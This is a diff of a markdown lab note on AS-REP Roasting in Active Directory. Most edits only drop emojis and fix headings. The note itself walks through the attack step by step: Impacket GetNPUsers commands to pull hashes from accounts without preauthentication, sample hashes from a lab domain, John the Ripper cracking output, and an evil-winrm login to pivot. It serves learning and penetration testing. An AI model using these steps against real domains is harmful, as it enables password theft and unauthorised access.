@@ -1,11 +1,11 @@
 # AS-REP Roasting
 
-## 📖 Concept
+## Concept
 AS-REP (Authentication Service Response) Roasting is a Kerberos attack that targets user accounts configured with the "Do not require Kerberos preauthentication" setting. 
 
 Normally, when a user requests a Ticket Granting Ticket (TGT), they must prove their identity via preauthentication (using their password hash to encrypt a timestamp). If preauthentication is disabled, the Domain Controller returns the TGT (encrypted with the user's hash) to *anyone* who asks for it. An attacker can request this ticket and crack the hash offline to recover the plaintext password.
 
-## 🎯 Prerequisites
+## Dependencies 
 - A Domain Controller (DC) with an account that has preauthentication disabled.
 - Network access to the DC (TCP/UDP 88 - Kerberos).
 - Impacket suite installed on the attacker machine.
@@ -13,9 +13,9 @@ Normally, when a user requests a Ticket Granting Ticket (TGT), they must prove t
 
 ---
 
-## 🛠️ Step-by-Step Execution
+## Step-by-Step Execution
 
-### 1. Identify Vulnerable Accounts (Blind)
+## 1. Identify Vulnerable Accounts (Blind)
 If you have valid credentials, you can enumerate the domain to find vulnerable users using Impacket:
 ```bash
 GetNPUsers.py 'DOMAIN.LOCAL/Username:Password' -dc-ip <DC_IP> -request
@@ -40,7 +40,7 @@ $krb5asrep$baduser@AD-LAB.LOCAL:ccf8671fbb98ab6e0fc84671961015d9$b0252905e0f4a26
 naxy@kali ~ [192.168.56.104]#
 ```
 
-3. Crack the Hash
+## 3. Crack the Hash
 The output hash begins with $krb5asrep$23$. Move it to your cracking rig.
 Using John the Ripper:
 
@@ -70,7 +70,7 @@ $krb5asrep$baduser@AD-LAB.LOCAL:Password123!
 1 password hash cracked, 0 left
 naxy@kali ~ [192.168.56.104]#  
 ```
-4. Verify and Pivot
+## 4. Verify and Pivot
 Once cracked, use the plaintext password to authenticate:
 ```bash
 SMB/WinRM: evil-winrm -i <TARGET_IP> -u <USER> -p '<PASSWORD>'
